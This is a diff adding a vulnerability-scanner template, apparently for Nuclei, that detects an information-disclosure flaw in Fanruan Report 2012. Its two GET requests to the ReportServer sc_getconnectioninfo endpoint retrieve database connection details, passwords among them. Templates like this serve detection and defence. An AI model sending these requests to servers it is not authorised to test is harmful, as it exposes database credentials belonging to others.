@@ -1,0 +1,35 @@
+id: fanruanoa2012-disclosure
+info:
+  name: Fanruan Report 2012 Information Disclosure
+  severity: high
+  tags:
+  - oa
+  - java
+  - fanruan
+  - disclosure
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/ReportServer?op=fr_server&cmd=sc_getconnectioninfo'
+  - '{{BaseURL}}/WebReport/ReportServer?op=fr_server&cmd=sc_getconnectioninfo'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"connection"'
+    - '"name"'
+    - '"driver"'
+    - '"password"'
+    - '"url"'
+    - '"user"'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/json
